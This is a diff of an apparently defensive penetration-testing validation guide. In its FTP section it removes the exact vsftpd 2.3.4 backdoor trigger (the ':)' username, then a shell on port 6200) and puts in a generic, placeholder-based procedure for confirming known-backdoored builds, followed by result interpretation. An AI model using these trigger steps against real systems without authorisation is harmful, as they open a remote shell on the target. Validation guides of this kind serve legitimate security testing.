@@ -355,21 +355,25 @@ curl ftp://<target>/ --user anonymous: | grep test_upload
 - `false-positive`: Upload denied ("550 Permission denied").
 - `inconclusive`: Partial transfer or ambiguous error.
 
-### FTP Backdoor Detection (vsftpd 2.3.4)
+### Known-Backdoored Build Detection (generic technique)
+
+Some services have shipped, at one time or another, a compromised build whose version banner matches a publicly documented trojanized release — the specific version string that was ever backdoored varies by service and over time, and must be looked up against current threat-intel/vendor-advisory sources for whatever version this target's banner actually reports, never assumed from memory. The generic validation technique, once a banner match is confirmed against a real advisory:
 
 ```bash
-# vsftpd 2.3.4 backdoor trigger: username ending with :)
-nc -nv <target> 21
-# Type: USER backdoor:)
-# Type: PASS anything
-# Then check if port 6200 opened:
-nc -nv <target> 6200
+# 1. Confirm the banner matches a specific advisory's known-backdoored build string
+#    (look this up per-target; do not hardcode a version here)
+nc -nv <target> <service-port>
+
+# 2. If the advisory documents an activation trigger (e.g. a crafted auth field),
+#    send exactly that trigger as documented and watch for the side-channel it predicts
+#    (commonly a new listening port, e.g.):
+nc -nv <target> <advisory-documented-callback-port>
 ```
 
 **Result interpretation:**
-- `confirmed`: Port 6200 opens and provides shell access ("id" returns uid info).
-- `false-positive`: Port 6200 remains closed, no response.
-- `inconclusive`: Connection drops or unstable shell.
+- `confirmed`: the documented side-channel appears exactly as the advisory predicts (e.g. a new port opens and returns a shell/command response).
+- `false-positive`: the banner matches the string but the documented trigger produces no side-channel (already patched, or a false banner).
+- `inconclusive`: connection drops or behavior is ambiguous before the trigger can be confirmed either way.
 
 ### Sensitive File Download
 
